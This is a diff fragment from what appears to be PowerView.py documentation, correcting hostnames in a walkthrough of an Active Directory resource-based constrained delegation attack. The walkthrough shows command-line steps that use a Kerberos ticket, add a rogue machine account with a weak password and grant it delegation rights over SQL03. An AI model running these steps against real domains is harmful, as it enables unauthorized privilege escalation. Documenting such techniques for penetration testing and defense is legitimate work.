@@ -16,14 +16,14 @@ Using PowerView.py, perform the following steps to achieve privilege escalation:
 └─$ export KRB5CCNAME=ticket.ccache
 └─$ proxychains4 -q powerview domain.local/SQL03\$@10.10.10.10 --no-pass -k -ns 10.10.10.10
 [2024-01-17 21:15:43] LDAP Signing NOT Enforced!
-(LDAP)-[10.10.10.10]-[DOMAIN\admin]
+(LDAP)-[10.10.10.10]-[DOMAIN\SQL03$]
 PV > Get-Domain -Properties ms-DS-MachineAccountQuota
 ms-DS-MachineAccountQuota     : 10
 (LDAP)-[10.10.10.10]-[DOMAIN\SQL03$]
 PV > Add-DomainComputer -ComputerName POC113 -ComputerPass Password123
 [2024-01-17 21:17:16] Successfully added machine account POC113$ with password Password123.
-(LDAP)-[10.10.10.10]-[CORP\SQL01$]
-PV > Add-DomainObjectAcl -TargetIdentity SQL01 -PrincipalIdentity POC113 -Rights RBCD
+(LDAP)-[10.10.10.10]-[DOMAIN\SQL03$]
+PV > Add-DomainObjectAcl -TargetIdentity SQL03 -PrincipalIdentity POC113 -Rights RBCD
 [2024-01-17 21:17:23] Found principal identity dn CN=POC113,CN=Computers,DC=domain,DC=local
 [2024-01-17 21:17:23] Found target identity dn CN=SQL03,OU=SQL Servers,OU=Servers,OU=Domain,DC=domain,DC=local
 [2024-01-17 21:17:23] Adding rbcd privilege to SQL03
